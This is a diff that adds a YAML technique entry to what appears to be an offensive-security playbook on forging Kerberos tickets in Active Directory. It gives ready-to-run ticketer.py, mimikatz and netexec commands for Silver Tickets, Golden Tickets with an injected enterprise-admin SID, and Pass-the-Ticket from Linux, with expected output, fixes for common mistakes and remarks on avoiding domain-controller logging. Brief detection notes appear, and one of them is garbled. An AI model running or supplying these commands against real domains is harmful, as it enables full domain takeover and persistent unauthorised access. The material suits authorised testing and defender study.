@@ -1,0 +1,104 @@
+id: kerberos-tickets
+title: Kerberos Tickets (Golden, Silver & Pass-the-Ticket)
+category: ad
+description: Deep exploitation guide for forging Golden Tickets (krbtgt), Silver Tickets (CIFS, HTTP, MSSQL, HOST, WSMAN), Pass-the-Ticket injection, and lateral movement using forged TGS/TGT tickets.
+triggers:
+  ports:
+    - 88
+    - 445
+    - 389
+tags:
+  - kerberos
+  - silver-ticket
+  - golden-ticket
+  - pass-the-ticket
+  - rubeus
+  - mimikatz
+  - ticketer
+techniques:
+  - id: kerb-silver-ticket-impacket
+    title: Forge Silver Ticket for Target Service (Impacket ticketer.py)
+    phase: exploitation
+    purpose: Forge an offline Kerberos Service Ticket (TGS) using the target service account NTLM/AES hash to access specific service (CIFS, HTTP, MSSQL) without contacting DC.
+    commands:
+      - cmd: ticketer.py -nthash {{HASH}} -domain-sid {{DOMAIN_SID|S-1-5-21-...}} -domain {{DOMAIN|corp.local}} -spn cifs/{{TARGET_HOST|dc.corp.local}} -user-id 500 Administrator
+    expectedOutput:
+      - '[*] Creating basic ticket'
+      - '[*] Saving ticket in Administrator.ccache'
+    commonMistakes:
+      - Domain SID must be obtained from user account `whoami /user` or `lookupsid.py`.
+      - SPN format must match target service hostname exactly (e.g. `cifs/target.corp.local` or `MSSQLSvc/db.corp.local:1433`).
+    why: A service’s own account hash can sign a TGS for that service, so a forged Silver Ticket grants access to CIFS/HTTP/MSSQL without ever contacting the DC — no DC-side logging of the request.
+    detection: Service access with no preceding TGS-REQ at the DC; ticket anomalies (lifetime, PAC) on the target service are the main tell.
+    references:
+      - https://book.hacktricks.xyz/windows-hardening/active-directory-methodology/silver-ticket
+      - https://github.com/fortra/impacket
+    tags:
+      - kerberos
+      - ad
+      - forgery
+      - persistence
+  - id: kerb-silver-ticket-mimikatz
+    title: Forge Silver Ticket & Inject via Mimikatz (Windows)
+    phase: exploitation
+    purpose: Generate a Silver Ticket in memory on a Windows compromised host and immediately inject it into the current logon session (Pass-the-Ticket).
+    commands:
+      - cmd: mimikatz.exe "kerberos::golden /domain:{{DOMAIN|corp.local}} /sid:{{DOMAIN_SID|S-1-5-21-...}} /target:{{TARGET_HOST|dc.corp.local}} /service:cifs /rc4:{{HASH}} /user:Administrator /ptt" exit
+    expectedOutput:
+      - 'User      : Administrator'
+      - 'Domain    : corp.local'
+      - 'Service   : cifs'
+      - 'Target    : dc.corp.local'
+      - Gold Ticket successfully submitted for current session
+    commonMistakes:
+      - RC4 requires NTLM hash of the computer account (e.g. `DC01$`) or service account, NOT the administrator account.
+    why: Mimikatz forges the TGS in memory and injects it into the current logon session, so access to the target service happens entirely with an attacker-minted ticket.
+    detection: kerberos::ptt / in-memory ticket injection is an LSASS-interaction red flag; forged-PAC mismatches surface on the service.
+    references:
+      - https://wadcoms.github.io/
+    tags:
+      - kerberos
+      - ad
+      - forgery
+      - ptt
+  - id: kerb-golden-ticket-impacket
+    title: Forge Golden Ticket with krbtgt Hash (Full Domain Compromise)
+    phase: post-exploitation
+    purpose: Forge an offline Kerberos Ticket Granting Ticket (TGT) using the domain `krbtgt` NTLM or AES-256 key to achieve total domain persistence and admin access to any service.
+    commands:
+      - cmd: ticketer.py -nthash {{KRBTGT_HASH}} -domain-sid {{DOMAIN_SID|S-1-5-21-...}} -domain {{DOMAIN|corp.local}} -extra-sid {{ENTERPRISE_ADMIN_SID}} Administrator
+    expectedOutput:
+      - '[*] Creating basic ticket'
+      - '[*] Customizing ticket for Administrator'
+      - '[*] Saving ticket in Administrator.ccache'
+    commonMistakes:
+      - krbtgt hash must be acquired via DCSync (`secretsdump.py`).
+    why: The krbtgt key signs every TGT, so possessing it lets you forge a TGT for any user with arbitrary group SIDs — total, long-lived domain compromise independent of password changes.
+    detection: TGTs with anomalous lifetimes or SIDs, and TGS-REQs with no matching AS-REQ; the real fix/detection is krbtgt reuse after a double reset.
+    references:
+      - https://book.hacktricks.xyz/windows-hardening/active-directory-methodology/golden-ticket
+    tags:
+      - ad
+      - kerberos
+      - golden-ticket
+      - persistence
+  - id: kerb-pass-the-ticket-linux
+    title: Pass-the-Ticket (PTT) Execution on Linux
+    phase: exploitation
+    purpose: Export the forged or extracted `.ccache` ticket into the Linux environment variable `KRB5CCNAME` and execute remote administrative commands.
+    commands:
+      - cmd: export KRB5CCNAME=Administrator.ccache && netexec smb {{TARGET_HOST|dc.corp.local}} -k --use-kcache
+    expectedOutput:
+      - '[+] corp.local\\Administrator (Pwn3d!)'
+    commonMistakes:
+      - Target must be referenced by FQDN (e.g. `dc.corp.local`), NOT by raw IP, when using Kerberos authentication.
+      - Ensure system time is synchronized with DC within 5 minutes (`sudo rdate -n <DC_IP>` or `ntpdate`).
+    why: Kerberos accepts a valid ticket regardless of origin host, so exporting a .ccache into KRB5CCNAME lets Linux tooling (impacket, nxc) act as that identity against domain services.
+    detection: Service access from an unexpected (non-domain/Linux) host using a ticket that was never issued to it — source/host mismatch.
+    references:
+      - https://wadcoms.github.io/
+    tags:
+      - kerberos
+      - ad
+      - ptt
+      - linux
